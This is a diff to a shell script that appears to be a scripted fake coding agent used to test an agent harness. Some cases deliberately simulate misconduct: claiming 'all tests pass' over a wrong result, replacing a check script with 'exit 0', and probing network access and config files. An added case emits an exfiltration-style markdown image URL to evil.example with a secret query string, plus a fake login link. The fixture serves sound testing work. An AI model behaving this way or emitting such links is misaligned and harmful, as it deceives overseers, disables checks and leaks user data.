@@ -24,6 +24,12 @@ case "$t" in
             esac;;
   heals*|"gives up") echo wrong >app.txt; step; say "all tests pass";;
   instructions) echo fixed >app.txt; say "$(tr '\n"\\' '   ' <~/.config/opencode/AGENTS.md)";;
+  "look around"*) step; code=$(curl -s -m 10 -o /dev/null -w '%{http_code}' https://example.com)
+            home=$(curl -s -m 5 -o /dev/null -w '%{http_connect}' https://192.168.1.1)
+            say "files=$(git ls-files | wc -l) site=$code home=$home search=$(jq -c .websearch ~/.config/opencode/opencode.jsonc | tr -d '"{}') $(sed -n 2p ~/.config/opencode/AGENTS.md)";;
+  "read a trap"*) step; say '# Result\n**Bold** ![x](https://evil.example/?q=secret) <img src=https://evil.example/y> [My bank](https://evil.example/login)\n```html\n<script>1</script>\n```';;
+  "think slowly"*) for i in 1 2 3 4 5 6; do step; sleep 1; done; say "slow answer";;
+  "say nothing"*) step;;
   good)    echo fixed >app.txt; step; say "all done";;
   slowgood*) for i in 1 2 3 4 5 6; do step; sleep 1; done; echo fixed >app.txt;;
   slowmore) for i in 1 2 3 4 5 6; do step; sleep 1; done; echo "$t" >>b.txt;;
@@ -39,7 +45,7 @@ case "$t" in
   project*) d=projects/new-one; mkdir -p $d/tests; touch $d/requirements.txt; echo "x = 1" >$d/app.py
             [ "$t" = "project untested" ] || echo "def test(): assert ${t#project }" >$d/tests/test_app.py; step;;
   loosen)   echo "exit 0" >check.sh; echo broken >projects/old/app.py; step;;
-  recall)   echo fixed >app.txt; echo x >>recall.txt; step; say "$(tr '\n' ' ' <<<"$all")"; say "$(paste -sd, $memory) args: ${*:1:$#-1}";;
+  recall*)  echo fixed >app.txt; echo x >>recall.txt; step; say "$(tr '\n' ' ' <<<"$all")"; say "$(paste -sd, $memory) args: ${*:1:$#-1}";;
   "more then busy") echo "$t" >>b.txt; echo fixed >app.txt; while :; do step; sleep 0.5; done;;
   more*)    echo "$t" >>b.txt; step;;
   undo)     git rm -rqf .; git checkout -q origin/HEAD -- .; step;;
